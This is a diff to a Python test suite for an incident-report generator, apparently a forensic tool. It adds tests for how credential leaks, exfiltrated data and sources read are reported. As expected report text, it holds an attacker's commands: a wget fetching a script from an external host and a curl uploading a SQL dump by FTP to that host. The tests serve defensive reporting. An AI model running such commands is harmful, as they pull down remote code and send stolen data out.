@@ -112,8 +112,7 @@ class IncidentReportTest(unittest.TestCase):
                 self.assertIn("db_password", line("Credentials in clear"))
                 self.assertIn("private key", line("Credentials in clear"))
                 self.assertIn("after the first command", line("Credentials in clear"))
-                self.assertIn("Dump, archive or upload tool", line("Data taken out"))
-                self.assertIn("ET WEB_SERVER SQL Injection Attempt", line("IDS alerts"))
+                self.assertIn("ET WEB_SERVER SQL Injection Attempt: 1 alert (step 1).", line("IDS alerts"))
                 self.assertNotIn("Not seen", self.summary_of(text))
 
     def test_summary_shows_the_command_and_whether_it_ran(self):
@@ -126,6 +125,30 @@ class IncidentReportTest(unittest.TestCase):
                 self.assertIn(html.escape(f"wget http://{EXT}/x.sh") if name == "html" else f"wget http://{EXT}/x.sh",
                               cmd)
                 self.assertIn("in parameter q of /cgi-bin/x.cgi", cmd)   # where it sat: run, or only carried
+
+    def test_credentials_are_named_with_the_host_they_appeared_on(self):
+        # kinds and hosts listed apart paired db_password with db-01, where only the key appeared
+        for name, text in self.both():
+            with self.subTest(name):
+                cred = next(x for x in self.summary_of(text).splitlines() if "Credentials in clear" in x)
+                self.assertIn("db_password on web-01", cred)
+                self.assertIn("private key on db-01", cred)
+
+    def test_data_taken_out_shows_what_left_and_where(self):
+        # the rule's title said a tool may have run, not what was taken or where it went
+        for name, text in self.both():
+            with self.subTest(name):
+                out = next(x for x in self.summary_of(text).splitlines() if "Data taken out" in x)
+                self.assertIn(f"curl -T /tmp/a.sql ftp://{EXT}/", out)
+                self.assertIn("50.0 MB", out)
+                self.assertNotIn("Dump, archive or upload tool", out)
+                self.assertNotIn("…", out)
+
+    def test_sources_read_include_the_sources_of_every_step(self):
+        for name, text in self.both():
+            with self.subTest(name):
+                read = next(x for x in text[text.find("Scope and limits"):].splitlines() if "Sources read" in x)
+                self.assertIn("os · shell", read)
 
     def test_a_single_moment_is_one_time_not_a_range(self):
         for name, text in self.both():
@@ -248,6 +271,9 @@ class IncidentReportTest(unittest.TestCase):
     def test_scope_lines_end_with_a_period(self):
         scope = self.md[self.md.find("## Scope and limits"):]
         self.assertRegex(scope, r"- Sources read: [^\n]*\.\n")
+        for line in scope.splitlines()[1:]:          # the criteria too
+            if line.startswith("- "):
+                self.assertTrue(line.endswith("."), line)
 
     def test_context_action_names_the_context_table(self):
         acts = self.md[self.md.find("## Recommended actions"):self.md.find("## Scope")]
